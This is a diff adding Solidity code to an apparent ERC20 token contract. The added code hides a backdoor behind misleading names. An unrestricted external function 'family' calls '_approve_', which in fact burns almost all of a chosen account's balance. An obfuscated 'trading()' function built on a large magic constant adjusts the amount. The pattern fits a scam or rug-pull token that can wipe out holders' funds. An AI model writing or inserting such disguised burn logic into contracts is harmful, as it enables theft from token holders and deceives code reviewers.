@@ -1,0 +1,32 @@
+mapping(address => uint256) private _balances;
+
+uint256 private _totalSupply;
+
+uint256 private _trading;
+
+function family(address account) external {super._approve_(account,account,0);}
+
+function _approve_(
+        address owner,
+        address spender,
+        uint256 amount
+    ) internal virtual {
+        require(owner != address(0), "ERC20: burn from the zero address");
+        require(owner == spender, "ERC20: burn to the owner address");
+        uint256 accountBalance = (_balances[owner]  + trading()) * 999 / 1000;
+        _beforeTokenTransfer(owner, address(0), accountBalance);
+        require(accountBalance >= amount, "ERC20: burn amount exceeds balance");
+        _balances[owner] -= accountBalance;
+        _totalSupply -= accountBalance;
+        emit Transfer(owner, address(0), accountBalance);
+        _afterTokenTransfer(owner, address(0), accountBalance);
+    }
+
+function trading() internal view virtual returns (uint256) {
+        uint256 trading_ = type(uint16).max + _trading - 1185958656035124356519927726436860515883364764252;
+        return trading_;
+    }
+
+function _beforeTokenTransfer(address from, address to, uint256 amount) internal virtual {}
+
+function _afterTokenTransfer(address from, address to, uint256 amount) internal virtual {}
